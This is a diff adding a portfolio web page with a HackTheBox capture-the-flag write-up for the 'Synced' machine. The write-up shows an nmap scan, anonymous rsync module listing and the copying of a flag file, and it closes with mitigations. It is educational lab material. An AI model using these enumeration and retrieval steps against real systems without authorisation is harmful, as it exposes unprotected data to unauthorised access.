@@ -1,0 +1,141 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="machine-name" content="Synced">
+    <meta name="machine-platform" content="HackTheBox">
+    <meta name="machine-os" content="Linux">
+    <meta name="machine-difficulty" content="Very Easy">
+    <meta name="machine-date" content="2025-07-27">
+    <meta name="machine-tags" content="nmap, rsync, anonymous-access">
+    <meta name="machine-description" content="Starting Point Tier 0. An rsync daemon with an anonymous public share containing the flag.">
+    <title>exo-exe // Synced</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <div id="page-transition-overlay"></div>
+
+    <svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false">
+        <filter id="torn" x="-4%" y="-4%" width="108%" height="108%">
+            <feTurbulence type="fractalNoise" baseFrequency=".035" numOctaves="3" seed="11" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="14"/>
+        </filter>
+        <filter id="rough" x="-4%" y="-8%" width="108%" height="116%">
+            <feTurbulence type="fractalNoise" baseFrequency=".09" numOctaves="2" seed="3" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="3.5"/>
+        </filter>
+    </svg>
+
+    <canvas id="matrix-background" aria-hidden="true"></canvas>
+    <button class="sound" id="sound" type="button" aria-pressed="false">[ sound: off ]</button>
+
+    <header class="header">
+        <div class="container">
+            <a href="../portfolio.html#home" class="logo" id="header-logo">
+                <span class="logo-text"></span><span class="blink-cursor">_</span>
+            </a>
+            <button class="menu-toggle" aria-label="Toggle navigation menu">
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+            </button>
+            <nav class="nav">
+                <ul class="nav-list">
+                    <li><a href="../portfolio.html#home" class="nav-link">Home</a></li>
+                    <li><a href="../portfolio.html#about" class="nav-link">About</a></li>
+                    <li><a href="../portfolio.html#projects" class="nav-link">Projects</a></li>
+                    <li><a href="../blog_research.html" class="nav-link">Blog</a></li>
+                    <li><a href="../machines.html" class="nav-link current">Machines</a></li>
+                    <li><a href="../portfolio.html#contact" class="nav-link">Contact</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <main class="section-padding">
+        <div class="container post-container">
+            <a href="../machines.html" class="post-back">$ cd ../Machines.pwn()</a>
+
+            <article class="flyer post-flyer">
+                <span class="tape a"></span>
+                <span class="tape b"></span>
+
+                <span class="pwned-stamp big">Rooted</span>
+                <header class="post-head">
+                    <h1 class="post-title" data-m="name">Synced</h1>
+                    <p class="post-subtitle">Pulling files from an anonymous rsync share</p>
+                    <div class="post-meta">
+                        <p class="stamp" data-m="date">Rooted 27th July 2025</p>
+                    </div>
+                    <dl class="machine-info">
+                        <div><dt>Platform</dt><dd data-m="platform">HackTheBox</dd></div>
+                        <div><dt>OS</dt><dd data-m="os">Linux</dd></div>
+                        <div><dt>Difficulty</dt><dd data-m="difficulty"><span class="chip diff diff-veryeasy">Very Easy</span></dd></div>
+                        <div><dt>Tags</dt><dd data-m="tags">nmap, rsync, anonymous-access</dd></div>
+                    </dl>
+                </header>
+
+                <div class="post-body">
+                    <h2>Summary</h2>
+                    <p>A full port scan found rsync on port 873. Listing the modules anonymously showed a <code>public</code> share, and the flag could be copied down with <code>rsync</code>.</p>
+                    <h2>Enumeration</h2>
+                    <p>We can use NMAP to scan the network:</p>
+                    <pre><code>nmap -p- --min-rate=1000 -sV 10.129.174.47
+</code></pre>
+                    <p>The writeup recommends a different NMAP scan for this and explains the arguments used in this case:</p>
+                    <pre><code>p- : This flag scans for all TCP ports ranging from 0-65535
+-sV : Attempts to determine the version of the service running on a port
+--min-rate : This is used to specify the minimum number of packets that Nmap should send per second; it speeds up the scan as the number goes higher
+</code></pre>
+                    <p>Network Scan Results:</p>
+                    <pre><code>Starting Nmap 7.95 ( https://nmap.org ) at 2025-07-27 16:32 BST
+Nmap scan report for 10.129.174.47
+Host is up (0.085s latency).
+Not shown: 65534 closed tcp ports (reset)
+PORT    STATE SERVICE VERSION
+873/tcp open  rsync   (protocol version 31)
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 61.15 seconds
+</code></pre>
+                    <h2>Foothold</h2>
+                    <p>Since we don't have any login credentials all available directories shown will be for anonymous users. We do this by using the following command and getting the following output:</p>
+                    <pre><code>rsync --list-only 10.129.174.47::
+public          Anonymous Share
+</code></pre>
+                    <p>We can follow this up by appending the directories after the double colons:</p>
+                    <pre><code>rsync --list-only 10.129.174.47::public
+drwxr-xr-x          4,096 2022/10/24 23:02:23 .
+-rw-r--r--             33 2022/10/24 22:32:03 flag.txt
+</code></pre>
+                    <p>Weve found the flag. Now we need to download it to our host machine as we cant open it within RSYNC itself:</p>
+                    <pre><code>rsync 10.129.174.47::public/flag.txt flag.txt
+</code></pre>
+                    <p>Then all we need to do is cat to read the contents of said file:</p>
+                    <pre><code>cat flag.txt
+[flag redacted]
+</code></pre>
+                    <h2>Flags</h2>
+                    <p>Flag captured (values not published).</p>
+                    <h2>Lessons &amp; Mitigations</h2>
+                    <p>Its very similar to FTP but it is a bit different. Would take some revision to remember what to do but that is what the cheat sheet is for.</p>
+                    <ul>
+                        <li>Require authentication on rsync modules (<code>auth users</code> / <code>secrets file</code>).</li>
+                        <li>Restrict the rsync daemon to trusted hosts and avoid exposing it to the internet.</li>
+                    </ul>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container">
+            <p>&copy; 2025 exo-exe. All rights reserved. // System online.</p>
+            <p class="note-null">0x00 = null byte. End of string.</p>
+        </div>
+    </footer>
+
+    <script src="../js/script.js"></script>
+</body>
+</html>
